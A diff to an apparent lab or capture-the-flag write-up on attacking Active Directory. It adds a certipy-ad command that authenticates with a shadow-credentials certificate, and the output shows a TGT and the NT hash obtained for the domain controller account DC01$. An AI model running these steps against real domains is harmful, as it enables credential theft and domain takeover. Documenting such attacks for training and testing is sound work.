@@ -237,7 +237,21 @@ I now have the NT hash for this user
 Since i have GenericWrite i can do Shadow creds once again!
 
 ```python
+❯❯❯ certipy-ad auth -pfx xWQadi8A.pfx -password 'YjEkJ8MXCR91kr9FeyHa' -dc-ip 10.1.224.2 -domain MILLENNIUM.CORP -username 'DC01$'
+Certipy v5.1.0 - by Oliver Lyak (ly4k)
 
+/usr/lib/python3/dist-packages/certipy/lib/certificate.py:662: CryptographyDeprecationWarning: Parsed a serial number which wasn't positive (i.e., it was negative or zero), which is disallowed by RFC 5280. Loading this certificate will cause an exception in a future release of cryptography.
+  return pkcs12.load_key_and_certificates(pfx, password)[:-1]
+[*] Certificate identities:
+[*]     No identities found in this certificate
+[!] Could not find identity in the provided certificate
+[*] Using principal: 'dc01$@millennium.corp'
+[*] Trying to get TGT...
+[*] Got TGT
+[*] Saving credential cache to 'dc01.ccache'
+[*] Wrote credential cache to 'dc01.ccache'
+[*] Trying to retrieve NT hash for 'dc01$'
+[*] Got hash for 'dc01$@millennium.corp': aad3b435b51404eeaad3b435b51404ee:2608b492dbdf2163d00a7804c8aed4b7
 ```
 
 Now i have NT hash and a TGT for the `dc01$` account
